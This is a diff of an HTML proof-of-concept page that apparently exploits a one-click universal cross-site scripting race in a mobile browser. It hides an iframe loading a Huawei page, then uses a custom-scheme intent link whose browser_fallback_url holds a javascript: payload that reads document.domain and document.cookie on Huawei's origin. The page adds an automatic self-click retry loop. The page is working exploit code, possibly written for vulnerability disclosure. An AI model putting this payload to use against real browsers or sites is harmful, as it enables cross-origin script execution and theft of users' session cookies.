@@ -5,15 +5,14 @@
 <link rel="prefetch" href="https://www.huawei.com/robots.txt">
 </head>
 <body>
-<h3>单点击UXSS竞态</h3>
-<!-- 被动预热①：隐藏iframe孵化huawei站点renderer+拉取响应 -->
+<h3>单点击UXSS竞态v2：自动重试版</h3>
 <iframe src="https://www.huawei.com/robots.txt" style="width:1px;height:1px;opacity:0.05"></iframe>
-<p>页面打开后等几秒（预热完成），然后单击：</p>
+<p>页面打开后等几秒，然后单击（输了会自动重试~10次）：</p>
 <a id="go"
-   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-1click:'+document.domain+'|'+document.cookie);S.market_referrer=zzqx9k://warm;end"
+   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:if(location.host.indexOf('huawei')>-1){alert('UXSS-1click:'+document.domain+'|'+document.cookie)}else{document.getElementById('go').click()};S.market_referrer=zzqx9k://warm;end"
    style="font-size:22px">单击我</a>
 <script>
-  document.getElementById('go').addEventListener('click', function () {
+  go.addEventListener('click', function () {
     setTimeout(function () { location.href = 'https://www.huawei.com/robots.txt'; }, 0);
   });
 </script>
